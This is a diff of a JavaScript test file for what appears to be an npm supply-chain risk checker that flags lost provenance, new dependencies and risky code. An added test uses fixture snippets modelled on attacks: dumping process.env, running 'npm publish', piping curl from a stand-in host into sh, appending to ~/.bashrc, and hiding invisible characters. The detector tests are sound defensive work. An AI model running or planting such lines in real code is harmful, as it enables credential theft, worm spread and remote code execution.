@@ -622,6 +622,10 @@ test('Compare\'s badges flag the advisories affecting either version, Socket\'s 
   assert.doesNotMatch(await badges(side('gained', '1.0.0', attested(undefined)), side('gained', '1.1.0', attested(true))), /npm-compare-provenance/u, 'not one it gained')
   assert.doesNotMatch(await badges(side('kept-attested', '1.0.0', attested(true)), side('kept-attested', '1.1.0', attested(true))), /npm-compare-provenance/u)
 
+  // An account publishing where a CI npm trusts did, neither with provenance.
+  const byHand = await badges(side('by-hand', '1.0.0', { manifest: { trustedPublisher: 'GitHub Actions' } }), side('by-hand', '1.1.0', published('mallory')))
+  assert.match(byHand, /<li><span class="npm-extension npm-compare-provenance"\s+data-tooltip=Published by GitHub Actions \(1\.0\.0\), then by ~mallory \(1\.1\.0\)[^]*>Trusted publisher lost<\/span><\/li>/u)
+
   // The open version deprecated, its message in the tooltip, npm's
   // placeholder to its first sentence.
   const deprecated = message => ({ manifest: { deprecated: message } })
@@ -796,7 +800,7 @@ test('a dependency Compare lists new is tagged as the server\'s risk tells of it
   // version compared with, how old it was when the open one was published.
   const axios = [{ name: 'axios', version: '1.14.0' }, { name: 'axios', version: '1.14.1' }]
   const uncounted = tags({ name: 'crypto', opens: 'crypto', tier: null, level: 'is-unpopular', uncounted: true, created: '2026-03-30T05:57:32.867Z', gap: 66_265_133, compared: axios })
-  assert.match(uncounted, /<span class="npm-downloads-tier is-unpopular"\s+data-tooltip="No downloads counted by npm, which counts a package's from the day after it was first published">unpopular<\/span>/u)
+  assert.match(uncounted, /<span class="npm-downloads-tier is-unpopular" data-tooltip=No downloads counted by npm, which counts a package's from the day after it was first published>unpopular<\/span>/u)
   assert.match(uncounted, /<span class="npm-dependency-flag is-new" data-tooltip=First published on Mar 30, 2026 · 18 hours before 1\.14\.1 was · npm had no package by its name when 1\.14\.0 was published\s+\.tooltipContent=<div class="compare-tip">\s*<div class="compare-tip-head">New package<\/div>\s*<div>First published on Mar 30, 2026<\/div><div>18 hours before 1\.14\.1 was<\/div><div class="compare-tip-note">npm had no package by its name when 1\.14\.0 was published<\/div>\s*<\/div>\s+>18 hours old<\/span>$/u,
     'a line each in its tooltip')
   assert.match(tags({ name: 'taken-later', opens: 'taken-later', tier: null, level: 'is-unpopular', month: month(0, '2026-08-01'), created: '2026-04-02T06:00:00.000Z', gap: -192_482_000, compared: axios }),
@@ -926,6 +930,17 @@ test('Compare flags what code any file of the open version runs beyond itself, i
   assert.deepEqual(runs(await badges(base, version('1.0.2', { ...files, 'lib/b.js': "module.exports = x => eval(x)\nrequire('child_process')\n" }))),
     ['is-critical npm-held-file npm-files-runs | lib/b.js: eval (line 1), child_process (line 2, new); lib/same.js: eval (line 1) | eval, child_process'],
     'red for child_process new to lib/b.js, the eval it kept beside it')
+})
+
+test('what an attack does with code is flagged by a chip each: the whole environment read, npm published to, a shell command, a place run from later, and characters no one sees', async () => {
+  const files = { 'a.js': 'send(JSON.stringify(process.env))\n', 'b.js': 'execSync("npm publish")\n', 'c.sh': 'curl -s https://x.example/p | sh\n', 'd.js': 'appendFileSync("~/.bashrc", x)\n',
+    'e.js': `run('${'\u{E0101}'.repeat(1200)}')\n` }
+  const other = held({ integrity: 'worm@1.0.0', kind: 'sourcemap', json: { version: 3, sources: Object.keys(files), sourcesContent: Object.values(files) }, npm: { name: 'worm', version: '1.0.0' } })
+  npmOverviewBadges(other); await new Promise(resolve => { setImmediate(resolve) })
+  const chips = [...rendered(npmOverviewBadges(other)).matchAll(/<li><span class=npm-extension (is-\w+) npm-held-file npm-files-([\w-]+)[^]*?compare-tip-path">([^<]+)<\/span><span class="compare-tip-said">([^<]+)<[^]*?<span(?: class="sr-only")?>([^<]+)<\/span>/gu)]
+  assert.deepEqual(chips.map(([, tint, kind, path, , label]) => [tint, kind, path, label]), [['is-warn', 'whole-env', 'a.js', 'Whole env'], ['is-warn', 'publish', 'b.js', 'Publishes'],
+    ['is-warn', 'shell', 'c.sh', 'Shell'], ['is-warn', 'persistence', 'd.js', 'Persistence'], ['is-warn', 'invisible', 'e.js', 'Invisible characters']])
+  assert.equal(chips.at(-1)[4], '1,200')
 })
 
 test('Compare flags the credentials any file of the open version reaches for apart from the code it runs, each by its name, red where a file reaches for one anew', async () => {
